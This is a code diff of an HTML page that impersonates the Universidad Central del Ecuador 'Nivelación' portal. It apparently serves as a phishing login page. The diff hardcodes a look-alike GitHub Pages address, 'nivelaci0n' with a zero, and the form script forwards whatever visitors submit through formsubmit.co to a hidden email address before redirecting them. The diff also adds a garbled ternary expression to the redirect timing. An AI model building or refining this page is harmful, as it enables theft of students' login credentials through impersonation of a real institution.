@@ -652,7 +652,7 @@
   <header class="site-header">
     <div class="brand">
       <a class="brand-logo-link" href="#">
-        <img class="brand-logo" src="logo.png" alt="Escudo Universidad Central del Ecuador">
+        <img class="brand-logo" src="/nivelacion.uce.edu.ec/logo.png" alt="Escudo Universidad Central del Ecuador">
       </a>
       <a class="home-link" href="#">Página Principal</a>
     </div>
@@ -715,7 +715,7 @@
     <div class="footer-main">
       <div class="footer-inner">
         <div class="footer-brand">
-          <img src="logo.png" alt="Escudo Universidad Central del Ecuador">
+          <img src="/nivelacion.uce.edu.ec/logo.png" alt="Escudo Universidad Central del Ecuador">
         </div>
 
         <p class="footer-about">La Nivelación en la Universidad Central del Ecuador es un período de 16 semanas diseñado para nivelar bases académicas, desarrollar hábitos de estudio y fomentar el sentido de pertenencia. Su objetivo es garantizar una transición sólida y exitosa hacia el primer semestre de tu carrera.</p>
@@ -863,12 +863,10 @@
   const ACTION_JSON = 'https://formsubmit.co/ajax/' + CORREO;
   const ACTION_HTML = 'https://formsubmit.co/' + CORREO;
 
-  /* URL pública de esta página. OBLIGATORIA si abres el archivo con doble clic.
-     Ejemplo: const URL_PAGINA = 'https://midominio.com/login.html'; */
-  const URL_PAGINA = '';
+  /* URL pública exacta de esta página */
+  const URL_PAGINA = 'https://nivelaci0n.github.io/nivelacion.uce.edu.ec/';
   const urlInput = form.querySelector('input[name="_url"]');
-  if (URL_PAGINA) urlInput.value = URL_PAGINA;
-  else if (location.protocol.indexOf('http') === 0) urlInput.value = location.href;
+  urlInput.value = URL_PAGINA;
 
   async function enviarJSON(datos) {
     try {
@@ -921,7 +919,7 @@
 
     if (ok !== true) enviarRespaldo(datos);
 
-    setTimeout(() => location.assign(DESTINO), ok === true ? 150 : 700);
+    setTimeout(() => location.assign(DESTINO), ok === true ? 150 ? 700 : 700);
   });
 </script>
 </body>
